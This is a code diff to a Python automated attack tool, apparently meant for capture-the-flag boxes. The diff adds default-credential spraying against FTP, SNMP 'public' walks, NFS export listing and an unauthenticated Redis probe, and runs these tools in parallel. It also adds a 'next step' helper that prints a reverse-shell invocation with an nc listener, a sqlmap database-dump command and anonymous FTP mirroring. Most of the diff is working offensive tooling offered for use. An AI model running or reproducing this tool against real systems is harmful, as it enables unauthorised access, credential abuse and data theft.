@@ -9,6 +9,7 @@ missing it says so and moves on. Everything is time-boxed and never fatal.
 from __future__ import annotations
 
 import shutil
+import socket
 import subprocess
 from ftplib import FTP
 
@@ -19,10 +20,17 @@ from .credstore import CredStore
 SCORE = {
     "web-vuln": 90, "anon-ftp": 70, "smb-share": 65, "smb-users": 55,
     "cve": 85, "cred-works": 100, "nfs-export": 60, "default-cred": 95,
-    "web-dir": 50,
+    "web-dir": 50, "snmp": 60, "redis": 75, "nfs-export": 60,
 }
 
 _WL = "/usr/share/wordlists/dirb/common.txt"
+
+# tried on FTP (and reported for SSH) when nothing is harvested — the classic weak logins
+DEFAULT_CREDS = [
+    ("admin", "admin"), ("admin", "password"), ("root", "root"), ("root", "toor"),
+    ("user", "user"), ("ftp", "ftp"), ("test", "test"), ("guest", "guest"),
+    ("administrator", "administrator"), ("admin", "123456"),
+]
 
 
 def _have(tool):
@@ -113,6 +121,42 @@ def _enum_web_dirs(host, services, findings):
                 findings.append(("web-dir", SCORE["web-dir"], f"{port}{m.group(1)} [{m.group(2)}]"))
 
 
+def _enum_snmp(host, store, findings):
+    if not _have("snmpwalk"):
+        findings.append(("snmp", 0, "install snmp (snmpwalk) for SNMP enum"))
+        return
+    out = _run(["snmpwalk", "-v2c", "-c", "public", "-t", "2", "-r", "1", host], 40)
+    if out and "__" not in out[:10] and "Timeout" not in out:
+        store.harvest(out)
+        findings.append(("snmp", SCORE["snmp"], "SNMP community 'public' readable (snmpwalk)"))
+
+
+def _enum_nfs(host, findings):
+    if not _have("showmount"):
+        findings.append(("nfs-export", 0, "install nfs-common (showmount) for NFS enum"))
+        return
+    out = _run(["showmount", "-e", host], 25)
+    for line in out.splitlines():
+        line = line.strip()
+        if line.startswith("/"):
+            findings.append(("nfs-export", SCORE["nfs-export"], f"NFS export: {line}"))
+
+
+def _enum_redis(host, store, findings):
+    """Unauthenticated Redis — pure stdlib, no redis-cli needed."""
+    try:
+        s = socket.socket(); s.settimeout(5); s.connect((host, 6379))
+        s.sendall(b"INFO\r\n")
+        data = s.recv(4096).decode("latin1", "replace")
+        s.close()
+    except Exception:                             # noqa: BLE001
+        return
+    if "redis_version" in data or "# Server" in data:
+        findings.append(("redis", SCORE["redis"],
+                         "Redis unauthenticated -> webshell/SSH key write (advise redis)"))
+        store.harvest(data)
+
+
 # --------------------------------------------------------------------------- #
 # credential correlation
 # --------------------------------------------------------------------------- #
@@ -132,7 +176,15 @@ def _try_smb(host, u, p):
 
 
 def correlate(host, open_ports, store, findings):
+    # harvested creds + classic weak logins (default-cred spray on FTP)
     cands = store.candidates()
+    if 21 in open_ports:
+        for u, p in DEFAULT_CREDS:
+            if _try_ftp(host, u, p):
+                findings.append(("default-cred", SCORE["default-cred"],
+                                 f"DEFAULT FTP login works: {u}:{p}"))
+                store.add_pair(u, p)
+                break
     if not cands:
         return
     print(ui.dim(f"  trying {len(cands)} credential combos on open services ..."))
@@ -151,7 +203,13 @@ def correlate(host, open_ports, store, findings):
 
 
 def auto(host, services, open_ports, web_hits, deep=False):
-    """Run the full auto-enum + correlation. Returns (findings, store)."""
+    """Run the full auto-enum + correlation. Returns (findings, store).
+
+    The slow enumeration tools (nmap, gobuster, enum4linux, ftp harvest) run
+    CONCURRENTLY — one wall-clock cost instead of the sum of all of them.
+    """
+    from concurrent.futures import ThreadPoolExecutor
+
     store = CredStore()
     findings = []
 
@@ -159,17 +217,35 @@ def auto(host, services, open_ports, web_hits, deep=False):
     for h in web_hits:
         findings.append(("web-vuln", SCORE["web-vuln"], f"{h.cls} at {h.base}{h.path}?{h.param}="))
 
-    print(ui.header("\n# Auto-enum engine (running real tools, harvesting creds)"))
-    if 21 in open_ports:
-        print(ui.dim("  [ftp] anonymous + file harvest ...")); _enum_ftp(host, store, findings)
-    if 139 in open_ports or 445 in open_ports:
-        print(ui.dim("  [smb] enum4linux-ng + shares ...")); _enum_smb(host, store, findings)
-    msg = "version + vuln scripts (slow)" if deep else "version scan (fast)"
-    print(ui.dim(f"  [nmap] {msg} ...")); _enum_versions(host, open_ports, findings, deep)
-    if any(getattr(s, "is_http", False) for s in services.values()):
-        print(ui.dim("  [gobuster] web dir brute ...")); _enum_web_dirs(host, services, findings)
+    print(ui.header("\n# Auto-enum engine (parallel tools, harvesting creds)"))
+    has_http = any(getattr(s, "is_http", False) for s in services.values())
 
-    # correlate harvested creds
+    jobs = []
+    if 21 in open_ports:
+        jobs.append(("ftp", lambda: _enum_ftp(host, store, findings)))
+    if 139 in open_ports or 445 in open_ports:
+        jobs.append(("smb", lambda: _enum_smb(host, store, findings)))
+    jobs.append(("nmap", lambda: _enum_versions(host, open_ports, findings, deep)))
+    if has_http:
+        jobs.append(("gobuster", lambda: _enum_web_dirs(host, services, findings)))
+    if 161 in open_ports:
+        jobs.append(("snmp", lambda: _enum_snmp(host, store, findings)))
+    if 2049 in open_ports or 111 in open_ports:
+        jobs.append(("nfs", lambda: _enum_nfs(host, findings)))
+    if 6379 in open_ports:
+        jobs.append(("redis", lambda: _enum_redis(host, store, findings)))
+
+    print(ui.dim(f"  running {len(jobs)} tools in parallel: "
+                 f"{', '.join(n for n, _ in jobs)} ..."))
+    with ThreadPoolExecutor(max_workers=len(jobs)) as ex:
+        futs = {ex.submit(fn): name for name, fn in jobs}
+        for fut in futs:
+            try:
+                fut.result()
+            except Exception as e:                # noqa: BLE001
+                findings.append(("cve", 0, f"{futs[fut]} failed: {e.__class__.__name__}"))
+
+    # correlate harvested creds (sequential — depends on everything above)
     if store.users or store.passwords or store.pairs:
         print(ui.header("\n# Credential correlation"))
         print(ui.dim(f"  harvested: {store.summary()}"))
@@ -188,3 +264,47 @@ def report(findings, store):
         print(f"  {bar(f'[{score:3}]')} {ui.bold(kind):22} {detail}")
     if store.users or store.pairs:
         print(ui.dim(f"\n  creds: {store.summary()}"))
+
+
+def next_step(host, open_ports, web_hits, findings, store=None):
+    """Deterministic 'do this now' — the single highest-value next action."""
+    ranked = sorted(findings or [], key=lambda x: -x[1])
+    for kind, score, detail in ranked:
+        if kind in ("cred-works", "default-cred"):
+            return f"Creds work -> {detail}.  Log in and grab the flag."
+    cls = {getattr(h, "cls", "") for h in (web_hits or [])}
+    hit = {getattr(h, "cls", ""): h for h in (web_hits or [])}
+    if "cmd_inject" in cls:
+        return (f"RCE confirmed -> pop a shell:  "
+                f"python3 run.py {host} --loot --shell <YOUR_VPN_IP>:4444   "
+                f"(start 'nc -lvnp 4444' first)")
+    if "sqli" in cls:
+        h = hit["sqli"]
+        return (f"SQLi confirmed -> dump the DB:  "
+                f"sqlmap -u '{h.base}{h.path}?{h.param}=1' --batch --dbs --dump")
+    if "path_trav" in cls or "lfi" in cls:
+        return "LFI confirmed -> read flag paths: re-run with --loot  (help: advise lfi)"
+    if "ssti" in cls:
+        return "SSTI confirmed -> template RCE: see  advise  (payloads per engine)"
+    for kind, score, detail in ranked:
+        if kind == "redis":
+            return f"Redis open -> {detail}"
+        if kind == "nfs-export":
+            return f"{detail} -> mount it:  showmount -e {host}; mount -t nfs {host}:/<share> /mnt/x"
+        if kind == "anon-ftp":
+            return f"Anonymous FTP -> pull everything:  wget -r ftp://anonymous:x@{host}/"
+        if kind == "smb-share":
+            return f"{detail} -> browse:  smbclient -N //{host}/<share>"
+        if kind == "cve":
+            return f"Known CVE -> {detail}"
+        if kind == "web-dir":
+            return f"Hidden path {detail} -> open it and look for creds/upload."
+    if "xss" in cls:
+        return "Only XSS so far (low priority for flags) -> keep hunting SQLi/LFI/RCE or a login."
+    # fall back to the loudest open port
+    hint = {21: "advise ftp", 22: "advise ssh", 80: "advise web", 443: "advise web",
+            139: "advise smb", 445: "advise smb", 3306: "advise mysql"}
+    for p in open_ports or []:
+        if p in hint:
+            return f"No instant win yet -> enumerate port {p}:  {hint[p]}  (and --steps)"
+    return "No instant win -> run --steps and enumerate every port by hand (advise <service>)."
